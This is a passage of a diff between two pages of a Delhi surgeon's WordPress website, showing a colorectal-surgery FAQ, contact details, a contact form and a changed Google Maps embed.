-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																					<li><a><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 576 512"><path d="M316.9 18C311.6 7 300.4 0 288.1 0s-23.4 7-28.8 18L195 150.3 51.4 171.5c-12 1.8-22 10.2-25.7 21.7s-.7 24.2 7.9 32.7L137.8 329 113.2 474.7c-2 12 3 24.2 12.9 31.3s23 8 33.8 2.3l128.3-68.5 128.3 68.5c10.8 5.7 23.9 4.9 33.8-2.3s14.9-19.3 12.9-31.3L438.5 329 542.7 225.9c8.6-8.5 11.7-21.2 7.9-32.7s-13.7-19.9-25.7-21.7L381.2 150.3 316.9 18z" /></svg></a></li>
-																			</ul>
-															</div><!-- .commentor-content END -->
-						</div>
-					</div>
-				</div>
-					</div>
-
-		
-			</div>
-</div></div>				</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-e715833 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="e715833" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-188ec8d" data-id="188ec8d" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-a561b4b elementor-widget elementor-widget-spacer" data-id="a561b4b" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-14a75f5 elementor-widget elementor-widget-heading" data-id="14a75f5" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h2 class="elementor-heading-title elementor-size-default">FAQ's</h2>				</div>
-				</div>
-				<div class="elementor-element elementor-element-5fb2e5d elementor-widget-divider--view-line elementor-widget elementor-widget-divider" data-id="5fb2e5d" data-element_type="widget" data-e-type="widget" data-widget_type="divider.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-divider">
-			<span class="elementor-divider-separator">
-						</span>
-		</div>
-						</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-8ea623d elementor-section-full_width elementor-section-height-default elementor-section-height-default" data-id="8ea623d" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-e3510bb" data-id="e3510bb" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-f514153 elementor-widget__width-inherit elementor-widget-mobile__width-inherit elementor-widget elementor-widget-elementskit-accordion" data-id="f514153" data-element_type="widget" data-e-type="widget" data-widget_type="elementskit-accordion.default">
-				<div class="elementor-widget-container">
-					<div class="ekit-wid-con" >
-        <div class="elementskit-accordion accordion-4" id="accordion-6a2fbc930e1f1">
-
-            
-                <div class="elementskit-card active">
-                    <div class="elementskit-card-header" id="primaryHeading-0-f514153">
-                        <a href="#collapse-a7c2b486a2fbc930e1f1" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-a7c2b486a2fbc930e1f1" aria-expanded="true" aria-controls="Collapse-a7c2b486a2fbc930e1f1">
-                            
-                            <span class="ekit-accordion-title">Is Colorectal Surgery high risk?</span>
-
-                            
-                                <div class="ekit_accordion_icon_group">
-                                    <div class="ekit_accordion_normal_icon">
-                                        <!-- Normal Icon -->
-										<i class="icon icon-down-arrow1"></i>                                    </div>
-
-                                    <div class="ekit_accordion_active_icon">
-                                        <!-- Active Icon -->
-										<i class="icon icon-up-arrow"></i>                                    </div>
-                                </div>
-
-                            
-                                                    </a>
-                    </div>
-
-                    <div id="Collapse-a7c2b486a2fbc930e1f1" class=" show collapse" aria-labelledby="primaryHeading-0-f514153" data-parent="#accordion-6a2fbc930e1f1">
-
-                        <div class="elementskit-card-body ekit-accordion--content">
-                            <p>Colorectal surgery is generally considered safe, but like any surgery, it carries some risks. The complexity of the procedure, the patient's overall health, and the nature of the condition being treated can influence the risk level.</p>                        </div>
-
-                    </div>
-
-                </div><!-- .elementskit-card END -->
-
-                
-                <div class="elementskit-card ">
-                    <div class="elementskit-card-header" id="primaryHeading-1-f514153">
-                        <a href="#collapse-26c2f1c6a2fbc930e1f1" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-26c2f1c6a2fbc930e1f1" aria-expanded="false" aria-controls="Collapse-26c2f1c6a2fbc930e1f1">
-                            
-                            <span class="ekit-accordion-title">Who is the Best Colorectal Surgeon in Delhi?</span>
-
-                            
-                                <div class="ekit_accordion_icon_group">
-                                    <div class="ekit_accordion_normal_icon">
-                                        <!-- Normal Icon -->
-										<i class="icon icon-down-arrow1"></i>                                    </div>
-
-                                    <div class="ekit_accordion_active_icon">
-                                        <!-- Active Icon -->
-										<i class="icon icon-up-arrow"></i>                                    </div>
-                                </div>
-
-                            
-                                                    </a>
-                    </div>
-
-                    <div id="Collapse-26c2f1c6a2fbc930e1f1" class=" collapse" aria-labelledby="primaryHeading-1-f514153" data-parent="#accordion-6a2fbc930e1f1">
-
-                        <div class="elementskit-card-body ekit-accordion--content">
-                            <p>Dr. Pawanindra Lal is the Best Colorectal Surgeon in Delhi. With 35+ years of experience in treating a wide range of colorectal conditions, including complex surgeries for colon cancer, inflammatory bowel disease, and other digestive disorders, Dr. Lal has built a reputation for providing exceptional care. His expertise, coupled with his compassionate approach to patient care, ensures the highest level of treatment outcomes.</p>                        </div>
-
-                    </div>
-
-                </div><!-- .elementskit-card END -->
-
-                
-                <div class="elementskit-card ">
-                    <div class="elementskit-card-header" id="primaryHeading-2-f514153">
-                        <a href="#collapse-4ad40196a2fbc930e1f1" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-4ad40196a2fbc930e1f1" aria-expanded="false" aria-controls="Collapse-4ad40196a2fbc930e1f1">
-                            
-                            <span class="ekit-accordion-title">How painful is Colon Surgery?</span>
-
-                            
-                                <div class="ekit_accordion_icon_group">
-                                    <div class="ekit_accordion_normal_icon">
-                                        <!-- Normal Icon -->
-										<i class="icon icon-down-arrow1"></i>                                    </div>
-
-                                    <div class="ekit_accordion_active_icon">
-                                        <!-- Active Icon -->
-										<i class="icon icon-up-arrow"></i>                                    </div>
-                                </div>
-
-                            
-                                                    </a>
-                    </div>
-
-                    <div id="Collapse-4ad40196a2fbc930e1f1" class=" collapse" aria-labelledby="primaryHeading-2-f514153" data-parent="#accordion-6a2fbc930e1f1">
-
-                        <div class="elementskit-card-body ekit-accordion--content">
-                            <p>Pain levels after colon surgery can vary depending on the type of surgery and individual pain tolerance. Generally, patients experience some discomfort or pain after the procedure, which is typically managed with medication. Surgeons will also take measures to minimize pain during and after surgery, such as using minimally invasive techniques or providing adequate post-surgery pain management plans.</p>                        </div>
-
-                    </div>
-
-                </div><!-- .elementskit-card END -->
-
-                
-                <div class="elementskit-card ">
-                    <div class="elementskit-card-header" id="primaryHeading-3-f514153">
-                        <a href="#collapse-f4cc4fa6a2fbc930e1f1" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-f4cc4fa6a2fbc930e1f1" aria-expanded="false" aria-controls="Collapse-f4cc4fa6a2fbc930e1f1">
-                            
-                            <span class="ekit-accordion-title">How is life after Colon removal?</span>
-
-                            
-                                <div class="ekit_accordion_icon_group">
-                                    <div class="ekit_accordion_normal_icon">
-                                        <!-- Normal Icon -->
-										<i class="icon icon-down-arrow1"></i>                                    </div>
-
-                                    <div class="ekit_accordion_active_icon">
-                                        <!-- Active Icon -->
-										<i class="icon icon-up-arrow"></i>                                    </div>
-                                </div>
-
-                            
-                                                    </a>
-                    </div>
-
-                    <div id="Collapse-f4cc4fa6a2fbc930e1f1" class=" collapse" aria-labelledby="primaryHeading-3-f514153" data-parent="#accordion-6a2fbc930e1f1">
-
-                        <div class="elementskit-card-body ekit-accordion--content">
-                            <p>Life after colon removal can be manageable, though it may require some lifestyle adjustments. Most patients can return to their normal activities within a few weeks, but they may need to follow a specific diet and avoid certain foods to support digestion. In some cases, patients may need to adapt to changes in bowel function.</p>                        </div>
-
-                    </div>
-
-                </div><!-- .elementskit-card END -->
-
-                
-                <div class="elementskit-card ">
-                    <div class="elementskit-card-header" id="primaryHeading-4-f514153">
-                        <a href="#collapse-44bccad6a2fbc930e1f1" class="ekit-accordion--toggler elementskit-btn-link collapsed" data-ekit-toggle="collapse" data-target="#Collapse-44bccad6a2fbc930e1f1" aria-expanded="false" aria-controls="Collapse-44bccad6a2fbc930e1f1">
-                            
-                            <span class="ekit-accordion-title">How many hours does Colon Surgery take?</span>
-
-                            
-                                <div class="ekit_accordion_icon_group">
-                                    <div class="ekit_accordion_normal_icon">
-                                        <!-- Normal Icon -->
-										<i class="icon icon-down-arrow1"></i>                                    </div>
-
-                                    <div class="ekit_accordion_active_icon">
-                                        <!-- Active Icon -->
-										<i class="icon icon-up-arrow"></i>                                    </div>
-                                </div>
-
-                            
-                                                    </a>
-                    </div>
-
-                    <div id="Collapse-44bccad6a2fbc930e1f1" class=" collapse" aria-labelledby="primaryHeading-4-f514153" data-parent="#accordion-6a2fbc930e1f1">
-
-                        <div class="elementskit-card-body ekit-accordion--content">
-                            <p>The duration of colon surgery can vary based on the complexity of the procedure, but it typically takes between 2 to 4 hours. More complicated surgeries, such as those involving cancer or other significant conditions, may take longer. During this time, the surgeon will carefully address the necessary issues, ensuring precision and minimal risk.</p>                        </div>
-
-                    </div>
-
-                </div><!-- .elementskit-card END -->
-
-                                        </div>
-    </div>				</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-62ed034 elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="62ed034" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-100 elementor-top-column elementor-element elementor-element-1555136" data-id="1555136" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-f15fe50 elementor-widget elementor-widget-spacer" data-id="f15fe50" data-element_type="widget" data-e-type="widget" data-widget_type="spacer.default">
-				<div class="elementor-widget-container">
-							<div class="elementor-spacer">
-			<div class="elementor-spacer-inner"></div>
-		</div>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-2a5a299 elementor-widget elementor-widget-heading" data-id="2a5a299" data-element_type="widget" data-e-type="widget" data-widget_type="heading.default">
-				<div class="elementor-widget-container">
-					<h3 class="elementor-heading-title elementor-size-default">Contact Us</h3>				</div>
-				</div>
-					</div>
-		</div>
-					</div>
-		</section>
-				<section class="elementor-section elementor-top-section elementor-element elementor-element-123294c elementor-section-boxed elementor-section-height-default elementor-section-height-default" data-id="123294c" data-element_type="section" data-e-type="section" data-settings="{&quot;background_background&quot;:&quot;classic&quot;}">
-						<div class="elementor-container elementor-column-gap-default">
-					<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-0a5cc59" data-id="0a5cc59" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-a2de077 elementor-mobile-align-start elementor-icon-list--layout-traditional elementor-list-item-link-full_width elementor-widget elementor-widget-icon-list" data-id="a2de077" data-element_type="widget" data-e-type="widget" data-widget_type="icon-list.default">
-				<div class="elementor-widget-container">
-							<ul class="elementor-icon-list-items">
-							<li class="elementor-icon-list-item">
-											<span class="elementor-icon-list-icon">
-							<i aria-hidden="true" class="icon icon-location"></i>						</span>
-										<span class="elementor-icon-list-text">2nd Floor, Indraprastha Apollo Hospital, Room No. 1257, Gate No. 10, New Delhi, Delhi 110076</span>
-									</li>
-						</ul>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-d039e2f elementor-icon-list--layout-traditional elementor-list-item-link-full_width elementor-widget elementor-widget-icon-list" data-id="d039e2f" data-element_type="widget" data-e-type="widget" data-widget_type="icon-list.default">
-				<div class="elementor-widget-container">
-							<ul class="elementor-icon-list-items">
-							<li class="elementor-icon-list-item">
-											<span class="elementor-icon-list-icon">
-							<i aria-hidden="true" class="icon icon-phone-call1"></i>						</span>
-										<span class="elementor-icon-list-text">+91 9891209609,  011-23239279</span>
-									</li>
-						</ul>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-72a0fe0 elementor-icon-list--layout-traditional elementor-list-item-link-full_width elementor-widget elementor-widget-icon-list" data-id="72a0fe0" data-element_type="widget" data-e-type="widget" data-widget_type="icon-list.default">
-				<div class="elementor-widget-container">
-							<ul class="elementor-icon-list-items">
-							<li class="elementor-icon-list-item">
-											<span class="elementor-icon-list-icon">
-							<i aria-hidden="true" class="icon icon-email"></i>						</span>
-										<span class="elementor-icon-list-text">profplal@gmail.com</span>
-									</li>
-						</ul>
-						</div>
-				</div>
-				<div class="elementor-element elementor-element-f0276ca elementor-widget elementor-widget-google_maps" data-id="f0276ca" data-element_type="widget" data-e-type="widget" data-widget_type="google_maps.default">
+						<div class="elementor-element elementor-element-d9510e4 elementor-widget elementor-widget-google_maps" data-id="d9510e4" data-element_type="widget" data-e-type="widget" data-widget_type="google_maps.default">
 				<div class="elementor-widget-container">
 							<div class="elementor-custom-embed">
 			<iframe loading="lazy"
-					src="https://maps.google.com/maps?q=Dr.%20Prof%20Pawanindra%20Lal%3A%20Laparoscopic%20Surgeon%20in%20Delhi%20NCR%20%7C%20Robotic%2C%20Gallbladder%2C%20Hernia%2C%20Best%20Bariatric%20Surgeon%20in%20Delhi&#038;t=m&#038;z=18&#038;output=embed&#038;iwloc=near"
-					title="Dr. Prof Pawanindra Lal: Laparoscopic Surgeon in Delhi NCR | Robotic, Gallbladder, Hernia, Best Bariatric Surgeon in Delhi"
-					aria-label="Dr. Prof Pawanindra Lal: Laparoscopic Surgeon in Delhi NCR | Robotic, Gallbladder, Hernia, Best Bariatric Surgeon in Delhi"
+					src="https://maps.google.com/maps?q=Dr%20Pawanindra%20Lal%2C%20Gate%20No.%2010%2C%202nd%20Floor%2C%20Indraprastha%20Apollo%20Hospital%20Room%20No.%201257%2C%20New%20Delhi%2C%20Delhi%20110076lhi%2C%20Delhi%20110076&#038;t=m&#038;z=10&#038;output=embed&#038;iwloc=near"
+					title="Dr Pawanindra Lal, Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257, New Delhi, Delhi 110076lhi, Delhi 110076"
+					aria-label="Dr Pawanindra Lal, Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257, New Delhi, Delhi 110076lhi, Delhi 110076"
 			></iframe>
 		</div>
 						</div>
-				</div>
-					</div>
-		</div>
-				<div class="elementor-column elementor-col-50 elementor-top-column elementor-element elementor-element-04660b0" data-id="04660b0" data-element_type="column" data-e-type="column">
-			<div class="elementor-widget-wrap elementor-element-populated">
-						<div class="elementor-element elementor-element-4cb2077 elementor-widget elementor-widget-wpforms" data-id="4cb2077" data-element_type="widget" data-e-type="widget" data-widget_type="wpforms.default">
-				<div class="elementor-widget-container">
-					<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/services/colorectal-surgeon-in-delhi/" data-token="f5af8f1e1270faf1edfac7ac4cf06226" data-token-time="1781542775"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Colorectal Surgeon in Delhi"><input type="hidden" name="page_url" value="https://pawanindralal.com/services/colorectal-surgeon-in-delhi/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="1659"><input type="hidden" name="wpforms[post_id]" value="1659"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img loading="lazy" decoding="async" src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->				</div>
 				</div>
 					</div>
 		</div>
@@ -1358,7 +815,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 							<aside
 		class="footer-widget-area widget-area site-footer-focus-item footer-widget-area-inner" data-section="sidebar-widgets-footer-widget-3" aria-label="Footer Widget 3" role="region"		>
 			<section id="block-19" class="widget widget_block widget_media_image">
-<figure class="wp-block-image size-full is-resized"><img loading="lazy" decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
+<figure class="wp-block-image size-full is-resized"><img fetchpriority="high" decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
 </section><section id="block-24" class="widget widget_block widget_text">
 <p></p>
 </section>		</aside>
@@ -1399,7 +856,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 <h5 class="has-text-color wp-block-heading" style="color:#ffffff">Our Services</h5>
 </section><section id="nav_menu-1" class="widget widget_nav_menu"><nav class="menu-our-services-container" aria-label="Menu"><ul id="menu-our-services" class="menu"><li id="menu-item-2309" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2309"><a href="/services/appendix-surgeon-in-delhi/" class="menu-link">Appendix Surgeon in Delhi</a></li>
 <li id="menu-item-2304" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2304"><a href="/services/thyroid-surgeon-in-delhi/" class="menu-link">Thyroid Surgeon in Delhi</a></li>
-<li id="menu-item-2305" class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-1659 current_page_item menu-item-2305"><a href="/services/colorectal-surgeon-in-delhi/" aria-current="page" class="menu-link">Colorectal Surgeon in Delhi</a></li>
+<li id="menu-item-2305" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2305"><a href="/services/colorectal-surgeon-in-delhi/" class="menu-link">Colorectal Surgeon in Delhi</a></li>
 <li id="menu-item-2306" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2306"><a href="/services/hernia-surgeon-in-delhi/" class="menu-link">Hernia Surgeon in Delhi</a></li>
 <li id="menu-item-2307" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2307"><a href="/services/gallbladder-surgeon-in-delhi/" class="menu-link">Gallbladder Surgeon in Delhi</a></li>
 <li id="menu-item-2308" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2308"><a href="/services/bariatric-surgeon-in-delhi/" class="menu-link">Bariatric Surgeon in Delhi</a></li>
@@ -1413,8 +870,8 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				<div class="footer-bar-navigation"><nav class="site-navigation ast-flex-grow-1 navigation-accessibility footer-navigation" id="footer-site-navigation" aria-label="Site Navigation: Footer Menu" itemtype="https://schema.org/SiteNavigationElement" itemscope="itemscope"><div class="footer-nav-wrap"><ul id="astra-footer-menu" class="ast-nav-menu ast-flex astra-footer-vertical-menu astra-footer-tablet-vertical-menu astra-footer-mobile-vertical-menu"><li id="menu-item-2043" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-home menu-item-2043"><a href="/" class="menu-link">Home</a></li>
 <li id="menu-item-2046" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2046"><a href="/about/" class="menu-link">About</a></li>
 <li id="menu-item-2044" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2044"><a href="/blog/" class="menu-link">Blog</a></li>
-<li id="menu-item-2172" class="menu-item menu-item-type-post_type menu-item-object-page current-page-ancestor current-menu-ancestor current-menu-parent current-page-parent current_page_parent current_page_ancestor menu-item-2172"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"></span></a></li>
-<li id="menu-item-2045" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2045"><a href="/contact-us/" class="menu-link">Contact Us</a></li>
+<li id="menu-item-2172" class="menu-item menu-item-type-post_type menu-item-object-page menu-item-2172"><a aria-expanded="false" href="/services/" class="menu-link">Services<span role="button" class="dropdown-menu-toggle ast-header-navigation-arrow" tabindex="0" aria-expanded="false" aria-label="Menu Toggle" aria-haspopup="true"></span></a></li>
+<li id="menu-item-2045" class="menu-item menu-item-type-post_type menu-item-object-page current-menu-item page_item page-item-312 current_page_item menu-item-2045"><a href="/contact-us/" aria-current="page" class="menu-link">Contact Us</a></li>
 </ul></div></nav></div>			</div>
 							</div>
 										</div>
@@ -1462,7 +919,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				
 		
 				<div class="pum-content popmake-content" tabindex="0">
-			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/services/colorectal-surgeon-in-delhi/" data-token="f5af8f1e1270faf1edfac7ac4cf06226" data-token-time="1781542775"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Colorectal Surgeon in Delhi"><input type="hidden" name="page_url" value="https://pawanindralal.com/services/colorectal-surgeon-in-delhi/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="1659"><input type="hidden" name="wpforms[post_id]" value="1659"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
+			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/contact-us/" data-token="f5af8f1e1270faf1edfac7ac4cf06226" data-token-time="1781543432"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div 